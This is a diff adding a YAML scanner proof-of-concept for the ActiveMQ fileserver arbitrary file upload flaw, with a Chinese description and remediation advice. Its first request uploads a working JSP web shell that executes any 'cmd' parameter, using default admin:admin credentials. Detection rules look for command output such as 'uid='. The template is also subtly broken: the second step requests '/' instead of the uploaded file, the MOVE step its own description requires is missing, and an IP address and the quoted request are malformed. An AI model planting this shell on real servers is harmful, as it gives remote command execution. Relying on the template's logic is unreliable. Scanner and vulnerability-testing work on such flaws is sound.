@@ -1,0 +1,105 @@
+Id:
+VulnIde: 'vuln-Tss-1137-2'
+Name: 'ActiveMQ任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: PUT
+    Url: '/fileserver/2.jsp'
+    Headers: |-
+      Cookie: JSESSIONID=18wws8yzr1a04iz9gfpkkar3p
+      Authorization: Basic YWRtaW46YWRtaW4=
+      X-Forwarded-For: 8.8.8.8
+    PostData: |-
+      <%@ page import="java.io.*"%>
+      <%
+      out.print("Hello</br>");
+      String strcmd=request.getParameter("cmd");
+      String line=null;
+      Process p=Runtime.getRuntime().exec(strcmd);
+      BufferedReader br=new BufferedReader(new InputStreamReader(p.getInputStream()));
+      while((line=br.readLine())!=null){
+      out.print(line+"</br>");
+      }
+      %>
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: GET
+    Url: '/'
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】### ActiveMQ任意文件上传漏洞
+
+  该漏洞出现在fileserver应用中，ActiveMQ中的fileserver服务允许用户通过HTTP PUT方法上传文件到指定目录。Fileserver支持写入文件(不解析jsp),但是支持移动文件(Move)我们可以将jsp的文件PUT到Fileserver下,然后再通过Move指令移动到可执行目录下访问
+
+  使用vulhub一键搭建，靶机kali：192.168.1771.37
+
+  docker-compose up -d
+
+  环境搭建成功，浏览器访问：http://IP:8161
+
+  登录admin账号：默认账号admin/admin，抓包进行修改，使用PUT方法上传文件。ActiveMQ Web控制台分为三个应用程序：其中admin，api和fileserver，其中admin是管理员页面，api是界面，fileserver是用于存储文件的界面；admin和api需要先登录才能使用，fileserver不需要登录。
+
+  上传jsp文件（系统不稳定，有时成功有时失败），
+
+  PUT /fileserver/2.jsp HTTP/1.1
+  Host: 192.168.177.137:8161
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64; rv:47.0) Gecko/20100101 Firefox/47.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,en-US;q=0.5,en;q=0.3
+  Accept-Encoding: gzip, deflate
+  DNT: 1
+  Cookie: JSESSIONID=18wws8yzr1a04iz9gfpkkar3p
+  Authorization: Basic YWRtaW46YWRtaW4=
+  X-Forwarded-For: 8.8.8.8
+  Connection: close
+  Content-Length: 329
+
+  ");
+  String strcmd=request.getParameter("cmd");
+  String line=null;
+  Process p=Runtime.getRuntime().exec(strcmd);
+  BufferedReader br=new BufferedReader(new InputStreamReader(p.getInputStream()));
+  while((line=br.readLine())!=null){
+  out.print(line+"
+  ");
+  }
+  %>
+
+  使用MOVE方法移动文件，成功的包没截上，
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `2.jsp`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-64489）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://IP:8161'
+PocType: yaml
+PocNum: 2
+Hash: ""
